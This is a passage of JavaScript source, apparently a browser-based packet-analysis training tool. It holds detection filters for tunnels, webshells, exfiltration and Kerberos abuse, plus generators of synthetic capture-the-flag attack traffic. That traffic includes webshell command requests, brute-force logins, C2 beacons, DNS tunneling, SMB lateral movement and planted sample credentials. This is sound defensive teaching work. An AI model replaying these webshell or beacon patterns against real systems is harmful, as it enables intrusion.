+    ["#8 Wget download","http.user_agent contains \"wget\"","Linux tools on Windows"],
+    ["#9 Large POST","http.request.method == \"POST\" && http.content_length > 1000000","Data exfiltration"],
+    ["#10 Ngrok tunnel","http.host contains \"ngrok\"","C2 tunnel"],
+    ["#11 Serveo tunnel","http.host contains \"serveo\"","Reverse tunnel"],
+    ["#12 Webshell","http.request.uri contains \".php?cmd=\"","RCE attempt"],
+    ["#13 Webshell names","http.request.uri contains \"shell.\"","Common shell names"],
+    ["#14 Auth failures","http.response.code == 401","Brute force"],
+    ["#15 Large cookies","http.cookie contains \"session=\" && frame.len > 5000","Exfil via cookies"],
+    ["#33 Beacon heartbeat","http.request.uri contains \"heartbeat\"","C2 heartbeat"],
+    ["#34 Beacon check-in","http.request.uri contains \"checkin\"","C2 checkin"],
+    ["#40 HTTP PUT","http.request.method == \"PUT\"","File upload"]]},
+{t:"Port scans and TCP anomalies",b:"7 filters",how:"Scanners leave distinctive flag, window and port patterns.",
+ f:[["#16 RST scan","tcp.flags.reset == 1 && tcp.flags.syn == 0","Stealth scan"],
+    ["#17 Retransmissions","tcp.analysis.retransmission","Network issues or scan"],
+    ["#18 SMB scan","tcp.port == 445 && tcp.flags.syn == 1","Lateral recon"],
+    ["#19 RDP scan","tcp.port == 3389 && tcp.flags.syn == 1","Brute force prep"],
+    ["#20 SSH scan","tcp.port == 22 && tcp.flags.syn == 1","Linux targeting"],
+    ["#21 Nmap fingerprint","tcp.window_size < 1024 && tcp.flags.syn == 1","Scanner detection"],
+    ["#22 FIN scan","tcp.flags.fin == 1 && tcp.flags.syn == 0 && tcp.flags.ack == 0","Stealth"]]},
+{t:"SMB, lateral movement and Kerberos",b:"7 filters",how:"Windows network attacks: file drops, remote service creation, admin shares and ticket abuse.",
+ f:[["#23 SMB create file","smb2.cmd == 5","File drop via share"],
+    ["#24 Service create","dcerpc.opnum == 15","PSExec service creation"],
+    ["#25 Access denied","smb.nt_status == 0xc0000022","SMB brute force"],
+    ["#26 ADMIN$ access","smb2.filename contains \"ADMIN$\"","Lateral movement"],
+    ["#27 C$ access","smb2.filename contains \"C$\"","Lateral"],
+    ["#28 Golden ticket","kerberos.CNameString contains \"krbtgt\"","Kerberos abuse"],
+    ["#29 TGS request spike","kerberos.msg.type == 10","Kerberoasting"]]},
+{t:"TLS and CDN abuse",b:"4 filters",how:"Encrypted traffic still leaks names, ciphers and sizes.",
+ f:[["#30 CDN C2","tls.handshake.type == 1 && tls.handshake.extensions_server_name contains \"cloudfront\"","Abuse CDN"],
+    ["#31 Azure CDN C2","tls.handshake.extensions_server_name contains \"azureedge\"","Cloud fronting"],
+    ["#32 Weak cipher","ssl.handshake.ciphersuite == 0x000a","Old malware"],
+    ["#41 Large TLS","tls.app_data && frame.len > 10000","Encrypted exfil"]]},
+{t:"FTP, SMTP and ICMP exfiltration",b:"4 filters",how:"Classic channels for moving data or tools in and out.",
+ f:[["#36 FTP upload","ftp.request.command == \"STOR\"","Data theft"],
+    ["#37 FTP download","ftp.request.command == \"RETR\"","Tool download"],
+    ["#38 SMTP traffic","smtp","Email exfil"],
+    ["#39 ICMP tunnel","icmp.data.len > 64","Ping exfiltration"]]}
+]}];
+(function(){
+'use strict';
+const Q=s=>document.querySelector(s),E=(t,c,x)=>{const e=document.createElement(t);if(c)e.className=c;if(x!=null)e.textContent=x;return e},sleep=ms=>new Promise(r=>setTimeout(r,ms));
+let seed=20261127;const rnd=()=>(seed=(Math.imul(seed,1664525)+1013904223)>>>0)/4294967296,ri=(a,b)=>a+Math.floor(rnd()*(b-a+1));
+const AL='abcdefghijklmnopqrstuvwxyz0123456789',rs=n=>{let s='';while(n--)s+=AL[ri(0,35)];return s},junk=n=>{let s='';while(n--)s+=String.fromCharCode(ri(0,255));return s};
+const ME='192.168.1.10',GW='192.168.1.1',DNSS='8.8.8.8',WEB='10.10.10.20',FTPS='10.10.10.30',MAILS='10.10.10.40',ATK='45.77.101.9',INT='192.168.1.50',DC='192.168.1.20',FS='192.168.1.30';
+const MACS={'192.168.1.10':'08:00:27:3a:5c:91','192.168.1.1':'c8:3a:35:4e:11:20','192.168.1.50':'08:00:27:7d:20:4b','192.168.1.20':'00:0c:29:5e:a1:10','192.168.1.30':'00:0c:29:5e:b2:30'};
+const macOf=ip=>MACS[ip]||(ip.startsWith('127.')?'00:00:00:00:00:00':ip.startsWith('224.')?'01:00:5e:00:00:16':ip.startsWith('192.168.1.')?'08:00:27:'+(ip.split('.')[3]*7%256).toString(16).padStart(2,'0')+':aa:01':MACS[GW]);
+const HOSTS={'google.com':'142.250.190.78','www.google.com':'142.250.190.78','example.com':'93.184.216.34','www.example.com':'93.184.216.34','httpbin.org':'54.91.118.50','test.rebex.net':'195.144.107.198','ftp.dlptest.com':'44.204.18.62','smtp.example.com':'93.184.216.34','gmail-smtp-in.l.google.com':'142.251.10.27','stream.binance.com':'3.112.43.18','localhost':'127.0.0.1'};
+const isIP=s=>/^\d+\.\d+\.\d+\.\d+$/.test(s),resolve=h=>isIP(h)?h:HOSTS[h]||('104.'+(h.length*13%200+20)+'.'+(h.charCodeAt(0)%200+10)+'.'+(h.length*7%200+10));
+
+/* ---------- Display filter engine ---------- */
+const KNOWN=new Set(['frame','frame.len','frame.number','eth','eth.addr','ip','ip.src','ip.dst','ip.addr','tcp','tcp.port','tcp.srcport','tcp.dstport','tcp.stream','tcp.len','tcp.window_size','tcp.flags.syn','tcp.flags.ack','tcp.flags.fin','tcp.flags.reset','tcp.flags.push','tcp.analysis.retransmission','udp','udp.port','udp.srcport','udp.dstport','http','http.request','http.response','http.request.method','http.request.uri','http.response.code','http.host','http.user_agent','http.content_length','http.cookie','http.upgrade','websocket','tls','ssl','tls.app_data','tls.handshake.type','tls.handshake.extensions_server_name','tls.handshake.ciphersuite','ssl.handshake.ciphersuite','dns','dns.flags.response','dns.qry.type','dns.qry.name','dns.qry.name.len','dns.count.answers','smtp','smtp.req.command','smtp.req.parameter','smtp.response.code','ftp','ftp-data','ftp.request.command','ftp.request.arg','ftp.response.code','icmp','icmp.type','icmp.data.len','icmp.data_len','igmp','arp','smb2','smb2.cmd','smb2.filename','smb.nt_status','smb2.nt_status','dcerpc','dcerpc.opnum','kerberos','kerberos.CNameString','kerberos.msg.type']);
+const ipn=x=>x.split('.').reduce((a,b)=>a*256+(+b),0);
+const inNet=(ip,L)=>isIP(ip)&&Math.floor(ipn(ip)/Math.pow(2,32-L.b))===Math.floor(ipn(L.v)/Math.pow(2,32-L.b));
+const OPS={'==':'eq',eq:'eq','!=':'ne',ne:'ne','>':'gt',gt:'gt','>=':'ge',ge:'ge','<':'lt',lt:'lt','<=':'le',le:'le',contains:'ct',matches:'mt'};
+function lit(t){
+  if(t==null)throw new Error('Unexpected end of filter expression.');
+  if(t[0]==='"')return{k:'s',v:t.slice(1,-1).replace(/\\(["\\])/g,'$1')};
+  if(/^0x[0-9a-f]+$/i.test(t))return{k:'n',v:Number(t)};
+  const q=t.match(/^(\d+\.\d+\.\d+\.\d+)(?:\/(\d+))?$/);if(q)return{k:'ip',v:q[1],b:q[2]==null?32:+q[2]};
+  if(/^\d+$/.test(t))return{k:'n',v:+t};
+  if(/^([0-9a-f]{2}:){5}[0-9a-f]{2}$/i.test(t))return{k:'s',v:t.toLowerCase()};
+  throw new Error('"'+t+'" is not a valid value. Put text values in double quotes, for example "GET".');
+}
+function cmp(n,op,L){
+  let re;if(op==='mt'){if(L.k!=='s')throw new Error('"matches" needs a quoted regular expression.');try{re=new RegExp(L.v,'i')}catch(e){throw new Error('Invalid regular expression.')}}
+  const get=f=>{const v=f[n];return v===undefined?[]:Array.isArray(v)?v:[v]};
+  const eq=v=>L.k==='ip'?inNet(String(v),L):L.k==='n'?Number(v)===L.v:String(v)===L.v;
+  if(op==='eq')return f=>get(f).some(eq);
+  if(op==='ne')return f=>!get(f).some(eq);
+  if(op==='ct')return f=>get(f).some(v=>String(v).includes(String(L.v)));
+  if(op==='mt')return f=>get(f).some(v=>re.test(String(v)));
+  const c={gt:(a,b)=>a>b,ge:(a,b)=>a>=b,lt:(a,b)=>a<b,le:(a,b)=>a<=b}[op];
+  return f=>get(f).some(v=>L.k==='n'&&c(Number(v),L.v));
+}
+function compile(src){
+  src=src.trim();if(!src)return null;
+  if(/\{[^}]*\}/.test(src.replace(/"(?:\\.|[^"\\])*"/g,'')))throw new Error('Replace the {placeholder} with a real value, for example an IP address or a port number.');
+  const re=/\s*("(?:\\.|[^"\\])*"|&&|\|\||==|!=|>=|<=|>|<|!|\(|\)|[^\s()!<>=&|"]+)/y,tk=[];let m;
+  while(re.lastIndex<src.length){m=re.exec(src);if(!m){if(!src.slice(re.lastIndex).trim())break;throw new Error('Invalid character in filter near "'+src.slice(re.lastIndex).trim().slice(0,6)+'".')}tk.push(m[1])}
+  let i=0;const pk=()=>tk[i],nx=()=>tk[i++];
+  function prim(){
+    const t=nx();if(t==null)throw new Error('Unexpected end of filter expression.');
+    if(t==='('){const e=or();if(nx()!==')')throw new Error('Expected ")" to close the expression.');return e}
+    if(t==='!'||t==='not'){const e=prim();return f=>!e(f)}
+    if(!KNOWN.has(t))throw new Error('"'+t+'" is neither a field nor a protocol name.');
+    const n=t==='ssl'?'tls':t,op=OPS[pk()];
+    if(!op){const x=pk();if(x!=null&&!['&&','||','and','or',')'].includes(x))throw new Error('Unexpected "'+x+'" in filter.');return f=>f[n]!==undefined&&f[n]!==false}
+    nx();return cmp(n,op,lit(nx()));
+  }
+  function and(){let a=prim();while(pk()==='&&'||pk()==='and'){nx();const b=prim(),x=a;a=f=>x(f)&&b(f)}return a}
+  function or(){let a=and();while(pk()==='||'||pk()==='or'){nx();const b=and(),x=a;a=f=>x(f)||b(f)}return a}
+  const fn=or();if(i<tk.length)throw new Error('Unexpected "'+tk[i]+'" in filter.');return fn;
+}
+
+/* ---------- Packet model ---------- */
+let STN=0;
+function mk(L,proto,s,d,o){
+  const p=Object.assign({L,proto,s,d,pay:'',info:'',fl:{},extra:{},ipid:ri(1,65000)},o),pl=p.pay.length,n=p.blen!=null?p.blen:pl,f={};
+  p.len=p.flen||(L==='tcp'?54+n:L==='igmp'?46:42+n);
+  p.macs=p.macs||[macOf(d),macOf(s)];
+  f.frame=true;f['frame.len']=p.len;f.eth=true;f['eth.addr']=p.macs.slice();
+  if(L!=='arp'){f.ip=true;f['ip.src']=s;f['ip.dst']=d;f['ip.addr']=[s,d]}
+  if(L==='tcp'){const T=p.fl;f.tcp=true;f['tcp.srcport']=p.sp;f['tcp.dstport']=p.dp;f['tcp.port']=[p.sp,p.dp];f['tcp.flags.syn']=T.S?1:0;f['tcp.flags.ack']=T.A?1:0;f['tcp.flags.fin']=T.F?1:0;f['tcp.flags.reset']=T.R?1:0;f['tcp.flags.push']=T.P?1:0;f['tcp.len']=n;f['tcp.window_size']=p.win;f['tcp.stream']=p.st;
+    if(!p.info){const nm=[T.S&&'SYN',T.F&&'FIN',T.R&&'RST',T.P&&'PSH',T.A&&'ACK'].filter(Boolean).join(', ');p.info=p.sp+' \u2192 '+p.dp+' ['+nm+'] Seq='+p.rs+(T.A?' Ack='+p.ra:'')+' Win='+p.win+' Len='+n+(T.S?' MSS=1460 SACK_PERM WS=128':'')}}
+  if(L==='udp'){f.udp=true;f['udp.srcport']=p.sp;f['udp.dstport']=p.dp;f['udp.port']=[p.sp,p.dp]}
+  if(L==='icmp'||L==='arp'||L==='igmp')f[L]=true;
+  Object.assign(f,p.extra);if(f['tcp.analysis.retransmission'])p.info='[TCP Retransmission] '+p.info;
+  p.f=f;return p;
+}
+function conn(c,s,dp,sp){const st={id:STN++,c,s,dp,sp:sp||ri(32768,60999),cs:ri(1e8,9e8),ss:ri(1e8,9e8),iface:(c.startsWith('127.')||s.startsWith('127.'))?'lo':'eth0'};st.c0=st.cs;st.s0=st.ss;return st}
+function seg(st,cl,fl,pay,o){
+  o=o||{};pay=pay||'';const n=o.blen!=null?o.blen:pay.length,seq=cl?st.cs:st.ss,ack=cl?st.ss:st.cs;
+  const p=mk('tcp',o.proto||'TCP',cl?st.c:st.s,cl?st.s:st.c,{sp:cl?st.sp:st.dp,dp:cl?st.dp:st.sp,fl,pay,seq,ack:fl.A?ack:0,rs:seq-(cl?st.c0:st.s0),ra:ack-(cl?st.s0:st.c0),win:o.win||(cl?64240:65535),st:st.id,cl,blen:o.blen,flen:o.flen,info:o.info||'',extra:o.x||{},iface:st.iface});
+  const adv=n+(fl.S?1:0)+(fl.F?1:0);if(cl)st.cs+=adv;else st.ss+=adv;return p;
+}
+const hs=(st,o)=>[seg(st,1,{S:1},'',o),seg(st,0,{S:1,A:1}),seg(st,1,{A:1})];
+const closeC=st=>[seg(st,1,{F:1,A:1}),seg(st,0,{F:1,A:1}),seg(st,1,{A:1})];
+const closeS=st=>[seg(st,0,{F:1,A:1}),seg(st,1,{F:1,A:1}),seg(st,0,{A:1})];
+const talk=(st,cl,pay,o)=>{const d=seg(st,cl,{P:1,A:1},pay,o);return o&&o.noack?[d]:[d,seg(st,!cl,{A:1})]};
+function hreq(st,m,uri,host,hd,body,x){
+  x=x||{};hd=hd||[];const h=[m+' '+uri+' HTTP/1.1','Host: '+host].concat(hd);if(body!=null)h.push('Content-Length: '+(x.cl||body.length));
+  const e={http:true,'http.request':true,'http.request.method':m,'http.request.uri':uri,'http.host':host};
+  hd.forEach(l=>{const k=l.slice(0,l.indexOf(':')).toLowerCase(),v=l.slice(l.indexOf(':')+2);if(k==='user-agent')e['http.user_agent']=v;if(k==='cookie')e['http.cookie']=v;if(k==='upgrade')e['http.upgrade']=v});
+  if(body!=null)e['http.content_length']=x.cl||body.length;
+  return talk(st,1,h.join('\r\n')+'\r\n\r\n'+(body||''),{proto:'HTTP',info:m+' '+uri+' HTTP/1.1',x:e,flen:x.flen,blen:x.blen});
+}
+function hres(st,code,rsn,hd,body){
+  hd=hd||[];const h=['HTTP/1.1 '+code+' '+rsn].concat(hd);if(code!==101)h.push('Content-Length: '+body.length);
+  return talk(st,0,h.join('\r\n')+'\r\n\r\n'+body,{proto:'HTTP',info:'HTTP/1.1 '+code+' '+rsn+(/json/.test(hd.join())?'  (application/json)':code===101?'':'  (text/html)'),x:{http:true,'http.response':true,'http.response.code':code,'http.content_length':body.length}});
+}
+const CS=[4865,4866,4867,49195,49199,49196,49200];
+function tlsStream(c,s,sni,o){
+  o=o||{};const st=conn(c,s,o.port||443),v=o.weak?'TLSv1.2':'TLSv1.3',cs=o.weak?[10,47,53]:CS;
+  const x={tls:true,'tls.handshake.type':1,'tls.handshake.extensions_server_name':sni,'tls.handshake.ciphersuite':cs,'ssl.handshake.ciphersuite':cs};
+  const ch='\x16\x03\x01\x01\x20\x01\x00\x01\x1c\x03\x03'+junk(32)+'\x00'+cs.map(n=>String.fromCharCode(n>>8,n&255)).join('')+'\x00\x00\x00'+String.fromCharCode(sni.length)+sni+junk(40);
+  const r=[...hs(st),...talk(st,1,ch,{proto:v,info:'Client Hello (SNI='+sni+')',x}),...talk(st,0,'\x16\x03\x03\x00\x7a\x02\x00\x00\x76\x03\x03'+junk(100),{proto:v,info:'Server Hello, Change Cipher Spec',x:{tls:true,'tls.handshake.type':2}})];
+  for(let i=0;i<(o.n||3);i++){const big=o.big&&i===1,n=ri(80,300),pl='\x17\x03\x03'+String.fromCharCode(n>>8,n&255)+junk(n);
+    r.push(...talk(st,i%2===0,big?pl.slice(0,120):pl,{proto:v,info:'Application Data',x:{tls:true,'tls.app_data':true},blen:big?14536:undefined,flen:big?14590:undefined}))}
+  return r.concat(closeC(st));
+}
+function dns(name,type,srv,o){
+  o=o||{};const c=o.c||ME,sp=ri(33000,60999),id=ri(256,65535),tn={1:'A',28:'AAAA',255:'ANY',16:'TXT'}[type]||'type '+type,h=id.toString(16).padStart(4,'0');
+  const lab=name.split('.').map(l=>String.fromCharCode(l.length)+l).join('')+'\0',qw=String.fromCharCode(id>>8,id&255,1,0,0,1,0,0,0,0,0,0)+lab+String.fromCharCode(0,type&255,0,1);
+  const q=mk('udp','DNS',c,srv,{sp,dp:53,pay:qw,info:'Standard query 0x'+h+' '+tn+' '+name,extra:{dns:true,'dns.flags.response':0,'dns.qry.type':type,'dns.qry.name':name,'dns.qry.name.len':name.length,'dns.count.answers':0}});
+  if(o.noresp)return[q];
+  const ans=o.ans||resolve(name),na=o.nx?0:1;
+  const r=mk('udp','DNS',srv,c,{sp:53,dp:sp,pay:String.fromCharCode(id>>8,id&255,0x81,o.nx?0x83:0x80,0,1,0,na,0,0,0,0)+lab+String.fromCharCode(0,type&255,0,1)+(na?'\xc0\x0c\x00\x01\x00\x01\x00\x00\x01\x2c\x00\x04'+ans.split('.').map(x=>String.fromCharCode(+x)).join(''):''),
+    info:'Standard query response 0x'+h+' '+(o.nx?'No such name '+tn+' '+name:tn+' '+name+' '+tn+' '+ans),extra:{dns:true,'dns.flags.response':1,'dns.qry.type':type,'dns.qry.name':name,'dns.qry.name.len':name.length,'dns.count.answers':na}});
+  return[q,r];
+}
+function echo(s,d,id,seq,len,reply,data){
+  const dl=data||('\x08\x09\x0a\x0b\x0c\x0d\x0e\x0f'+Array.from({length:len-8},(_,k)=>String.fromCharCode(16+k%48)).join(''));
+  return mk('icmp','ICMP',s,d,{pay:dl,sp:id,seq,info:'Echo (ping) '+(reply?'reply  ':'request')+' id=0x'+id.toString(16).padStart(4,'0')+', seq='+seq+'/'+seq*256+', ttl='+(reply?117:64),extra:{icmp:true,'icmp.type':reply?0:8,'icmp.data.len':dl.length,'icmp.data_len':dl.length}});
+}
+function arpReq(ip){
+  return[mk('arp','ARP',ME,ip,{macs:['ff:ff:ff:ff:ff:ff',MACS[ME]],op:1,sha:MACS[ME],tha:'00:00:00:00:00:00',info:'Who has '+ip+'? Tell '+ME,extra:{arp:true}}),
+         mk('arp','ARP',ip,ME,{macs:[MACS[ME],macOf(ip)],op:2,sha:macOf(ip),tha:MACS[ME],info:ip+' is at '+macOf(ip),extra:{arp:true}})];
+}
+/* SMTP */
+function smtpOpen(c,s){const st=conn(c,s,25);return{st,data:false,p:[...hs(st),...talk(st,0,'220 mx.mail-lab.net ESMTP Postfix\r\n',{proto:'SMTP',info:'S: 220 mx.mail-lab.net ESMTP Postfix',x:{smtp:true,'smtp.response.code':220}})]}}
+function smtpLine(S,line){
+  const body=S.data&&line!=='.',cmd=body?line.split(/[ :]/)[0]:line.split(' ')[0].toUpperCase(),arg=line.split(' ')[1]||'';let r=null,end=false;
+  const pk=talk(S.st,1,line+'\r\n',{proto:'SMTP',info:'C: '+(line||'(blank line)'),x:{smtp:true,'smtp.req.command':cmd,'smtp.req.parameter':line.slice(cmd.length).trim()},noack:!body});
+  if(!body){
+    if(S.data&&line==='.'){S.data=false;r='250 2.0.0 Ok: queued as '+rs(8).toUpperCase()}
+    else{r={HELO:'250 mx.mail-lab.net Hello '+arg,EHLO:'250-mx.mail-lab.net\r\n250-AUTH PLAIN LOGIN\r\n250 8BITMIME',MAIL:'250 2.1.0 Ok',RCPT:'250 2.1.5 Ok',DATA:'354 End data with <CR><LF>.<CR><LF>',QUIT:'221 2.0.0 Bye',AUTH:'235 2.7.0 Authentication successful',RSET:'250 2.0.0 Ok',NOOP:'250 2.0.0 Ok'}[cmd]||'502 5.5.2 Error: command not recognized';if(cmd==='DATA'&&r[0]==='3')S.data=true;if(cmd==='QUIT')end=true}
+    pk.push(...talk(S.st,0,r+'\r\n',{proto:'SMTP',info:'S: '+r.split('\r\n')[0],x:{smtp:true,'smtp.response.code':+r.slice(0,3)}}));
+    if(end)pk.push(...closeC(S.st));
+  }
+  return{pk,reply:r,end};
+}
+/* FTP */
+const ftpR=(st,code,txt)=>talk(st,0,code+' '+txt+'\r\n',{proto:'FTP',info:'Response: '+code+' '+txt,x:{ftp:true,'ftp.response.code':code,'ftp.response.arg':txt}});
+const ftpC=(st,cmd,arg)=>{const l=arg?cmd+' '+arg:cmd;return talk(st,1,l+'\r\n',{proto:'FTP',info:'Request: '+l,x:{ftp:true,'ftp.request.command':cmd,'ftp.request.arg':arg||''},noack:true})};
+function ftpOpen(c,s){const st=conn(c,s,21);return{st,c,s,p:[...hs(st),...ftpR(st,220,'(vsFTPd 3.0.5)')]}}
+function ftpData(c,s,txt,up){const st=conn(c,s,ri(50000,50999));return[...hs(st),...talk(st,up,txt,{proto:'FTP-DATA',info:'FTP Data: '+txt.length+' bytes',x:{'ftp-data':true}}),...closeC(st)]}
+/* ---------- Synthetic traffic: CTF and attack hunting ---------- */
+const SIMS={};
+function noise(){const o=[...dns('example.com',1,DNSS),...tlsStream(ME,'93.184.216.34','example.com',{n:2})],st=conn(ME,WEB,80);
+  o.push(...hs(st),...hreq(st,'GET','/index.html','intranet.corp.local',['User-Agent: Mozilla/5.0']),...hres(st,200,'OK',['Content-Type: text/html'],'<html>Welcome</html>'),...closeC(st));return o}
+SIMS.ctf=['CTF capture: web logins, secrets in HTTP, FTP and SMTP credentials',function(){
+  const o=noise(),h='portal.ctf.local',ua='User-Agent: Mozilla/5.0 (X11; Linux x86_64)';
+  const web=(m,uri,hd,body,res)=>{const st=conn(ME,WEB,80);o.push(...hs(st),...hreq(st,m,uri,h,[ua].concat(hd||[]),body),...hres(st,...res),...closeC(st))};
+  ['admin123','password','letmein','qwerty','welcome1','Summer2024','Pa$$w0rd!'].forEach((w,i)=>web('POST','/login',['Content-Type: application/x-www-form-urlencoded'],'username=admin&password='+w,i<6?[401,'Unauthorized',['Content-Type: text/plain'],'Invalid credentials']:[200,'OK',['Content-Type: application/json','Set-Cookie: session=7f3a9c1e5b2d48a6; Path=/; HttpOnly'],'{"status":"ok","redirect":"/dashboard"}']));
+  web('GET','/payroll/report.html',['Authorization: Basic '+btoa('hr_admin:Payr0ll#2024')],null,[200,'OK',['Content-Type: text/html'],'<h1>Payroll Q4</h1><table><tr><td>A. Reyes</td><td>52,000</td></tr></table>']);
+  web('GET','/api/v2/status?api_key=sk_live_51Hx9fA2eZvKYlo2C',[],null,[200,'OK',['Content-Type: application/json'],'{"service":"ok","version":"2.4.1"}']);
+  web('GET','/api/v1/export',['Accept: application/json'],null,[200,'OK',['Content-Type: application/json'],'[{"name":"A. Reyes","card":"4111111111111111","exp":"09/27"},{"name":"M. Cruz","card":"5500005555555559","exp":"02/28"},{"name":"L. Tan","card":"378282246310005","exp":"11/26"}]']);
+  web('GET','/backup/config.php.bak',[],null,[200,'OK',['Content-Type: text/plain'],'DB_HOST=10.10.10.50\nDB_USER=root\nDB_PASS=S3cr3t_DB!2024\nAPP_ENV=production\n']);
+  const f=ftpOpen(ME,FTPS);o.push(...f.p,...ftpC(f.st,'USER','ftpadmin'),...ftpR(f.st,331,'Please specify the password.'),...ftpC(f.st,'PASS','Ftp@dm1n!'),...ftpR(f.st,230,'Login successful.'),...ftpC(f.st,'QUIT'),...ftpR(f.st,221,'Goodbye.'),...closeC(f.st));
+  const S=smtpOpen(ME,MAILS);o.push(...S.p);
+  ['EHLO ctf.local','AUTH PLAIN '+btoa('\0mailuser\0M@ilP4ss'),'MAIL FROM:<hr@ctf.local>','RCPT TO:<it@ctf.local>','DATA','Subject: Your new account','','Employee portal password is Welcome#2024','.','QUIT'].forEach(l=>o.push(...smtpLine(S,l).pk));
+  return o}];
+SIMS.dns=['DNS recon, DGA, tunneling and rogue resolver',function(){
+  const o=[...dns('google.com',1,DNSS),...dns('corp-example.com',255,DNSS)];
+  for(let i=0;i<8;i++)o.push(...dns(rs(ri(10,14))+'.com',1,DNSS,{nx:1}));
+  o.push(...dns('pastebin.com',1,DNSS),...dns('raw.pastebin.com',1,DNSS),...dns('mail.'+rs(32)+'.ddns-cloud.net',1,DNSS),...dns(btoa('hello world exfiltration data packet')+'.t.exfil-dns.com',16,DNSS),
+    ...dns('intranet.corp.local',1,ATK,{c:INT}),...dns('update.microsoft-secure-login.com',1,DNSS,{ans:'185.199.110.153'}));
+  for(let i=0;i<4;i++)o.push(...dns(rs(8)+'.v6tun.net',28,DNSS));
+  return o}];
+SIMS.web=['HTTP abuse: scripts, tunnels, web shells, brute force, beacons',function(){
+  const o=[],h='shop.corp.local';
+  const rq=(m,uri,hd,body,res,x)=>{x=x||{};const st=conn(x.c||ATK,x.s||WEB,80);o.push(...hs(st),...hreq(st,m,uri,x.h||h,hd,body,x),...hres(st,...res),...closeC(st))};
+  const ok=[200,'OK',['Content-Type: text/plain'],'ok'],ua='User-Agent: Mozilla/5.0',no=[401,'Unauthorized',['Content-Type: text/plain'],'denied'];
+  rq('GET','/api/items',['User-Agent: python-requests/2.31.0'],null,[200,'OK',['Content-Type: application/json'],'[{"id":1,"item":"widget"}]']);
+  rq('GET','/files/tool.sh',['User-Agent: wget/1.21.4 (linux-gnu)'],null,[200,'OK',['Content-Type: text/x-sh'],'#!/bin/sh\necho pwned\n']);
+  rq('POST','/upload',['User-Agent: curl/8.4.0','Content-Type: multipart/form-data; boundary=xx'],'--xx\r\nContent-Disposition: form-data; name="f"; filename="db.bak"\r\n\r\n'+junk(60),ok,{cl:2400000,flen:1514,blen:1460});
+  rq('GET','/',[ua],null,ok,{h:'3f9a-185-12.ngrok.io'});rq('GET','/',[ua],null,ok,{h:'abc123.serveo.net'});
+  rq('GET','/uploads/img.php?cmd=whoami',[ua],null,[200,'OK',['Content-Type: text/plain'],'www-data\n']);
+  rq('GET','/uploads/shell.php?c=id',[ua],null,[200,'OK',['Content-Type: text/plain'],'uid=33(www-data) gid=33(www-data)\n']);
+  for(let i=0;i<4;i++)rq('POST','/admin/login',['User-Agent: hydra','Content-Type: application/x-www-form-urlencoded'],'user=admin&pass=pw'+i,no);
+  rq('GET','/account',[ua,'Cookie: session='+btoa(junk(300)).slice(0,400)],null,ok,{flen:5600,blen:5546});
+  for(let i=0;i<4;i++)rq('GET','/api/heartbeat?id=BX-77',['User-Agent: Mozilla/5.0 (compatible; MSIE 9.0)'],null,ok,{c:INT,s:ATK,h:'c2.update-sync.net'});
+  rq('GET','/checkin?host=WS-044',[ua],null,ok,{c:INT,s:ATK,h:'c2.update-sync.net'});
+  rq('PUT','/upload/data.bin',[ua,'Content-Type: application/octet-stream'],'RAWDATA-'+rs(24),ok);
+  return o}];
+SIMS.scan=['Port scans: SYN, RST, FIN, Nmap window, retransmissions',function(){
+  const o=[];
+  [DC,FS,WEB].forEach(t=>[22,445,3389,8080].forEach(pt=>{const st=conn(INT,t,pt),open=(t===WEB&&pt===22)||(t===DC&&pt===445);o.push(seg(st,1,{S:1},'',{win:512}));if(open)o.push(seg(st,0,{S:1,A:1}),seg(st,1,{R:1}));else o.push(seg(st,0,{R:1,A:1}))}));
+  const r=conn(INT,DC,3389);o.push(seg(r,1,{S:1},'',{win:512}));r.cs--;o.push(seg(r,1,{S:1},'',{win:512,x:{'tcp.analysis.retransmission':true}}));
+  [80,443].forEach(pt=>{const st=conn(INT,WEB,pt);o.push(seg(st,1,{F:1}),seg(st,0,{R:1,A:1}))});
+  return o}];
+SIMS.smb=['SMB lateral movement, PsExec-style service creation, Kerberos',function(){
+  const o=[],st=conn(INT,FS,445),u16=s=>s.split('').map(c=>c+'\0').join('');
+  const S=(cl,cmd,name,info,x)=>{const e=Object.assign({smb2:true,'smb2.cmd':cmd},x||{});if(name)e['smb2.filename']=name;return talk(st,cl,'\xfeSMB@\0\0\0'+junk(8)+(name?u16(name):''),{proto:'SMB2',info,x:e})};
+  const den={'smb.nt_status':0xc0000022,'smb2.nt_status':0xc0000022};
+  o.push(...hs(st),...S(1,0,'','Negotiate Protocol Request'),...S(0,0,'','Negotiate Protocol Response'));
+  for(let i=0;i<3;i++)o.push(...S(1,1,'','Session Setup Request, User: CORP\\svc_backup'),...S(0,1,'','Session Setup Response, Error: STATUS_ACCESS_DENIED',den));
+  o.push(...S(1,1,'','Session Setup Request, User: CORP\\administrator'),...S(0,1,'','Session Setup Response'),
+    ...S(1,3,'\\\\192.168.1.30\\ADMIN$','Tree Connect Request Tree: \\\\192.168.1.30\\ADMIN$'),...S(0,3,'','Tree Connect Response'),
+    ...S(1,5,'ADMIN$\\svcupdate.exe','Create Request File: ADMIN$\\svcupdate.exe'),...S(0,5,'','Create Response'),...S(1,9,'','Write Request Len:4096 Off:0'),
+    ...S(1,5,'C$\\Users\\Public\\x.dll','Create Request File: C$\\Users\\Public\\x.dll'),
+    ...talk(st,1,'\xfeSMB@\0\0\0'+junk(8)+'\\PIPE\\svcctl\0',{proto:'DCERPC',info:'Request: call_id: 2, Fragment: Single, opnum: 15, Ctx: 0 (svcctl)',x:{dcerpc:true,'dcerpc.opnum':15}}),
+    ...talk(st,0,'\xfeSMB@\0\0\0'+junk(12),{proto:'DCERPC',info:'Response: call_id: 2, Fragment: Single, Ctx: 0',x:{dcerpc:true}}),...closeC(st));
+  const K=(cn,t)=>mk('udp','KRB5',INT,DC,{sp:ri(40000,60000),dp:88,pay:'\x6a\x81\xb0\xa1\x03\x02\x01\x05\xa2\x03\x02\x01'+String.fromCharCode(t)+cn+'@CORP.LOCAL\0'+junk(30),info:({10:'AS-REQ',12:'TGS-REQ'})[t]+' cname='+cn,extra:{kerberos:true,'kerberos.msg.type':t,'kerberos.CNameString':cn}});
+  for(let i=0;i<5;i++)o.push(K('jsmith',10));o.push(K('krbtgt',10));for(let i=0;i<3;i++)o.push(K('svc_sql',12));
+  return o}];
+SIMS.tls=['TLS: CDN fronting, weak cipher, large encrypted transfer (nothing readable)',function(){
+  return[...tlsStream(ME,'142.250.190.78','www.google.com',{n:2}),...tlsStream(INT,'18.65.4.9','d1a2b3c4e5f6g7.cloudfront.net',{n:4}),...tlsStream(INT,'13.107.246.40','c2-update.azureedge.net',{n:4}),
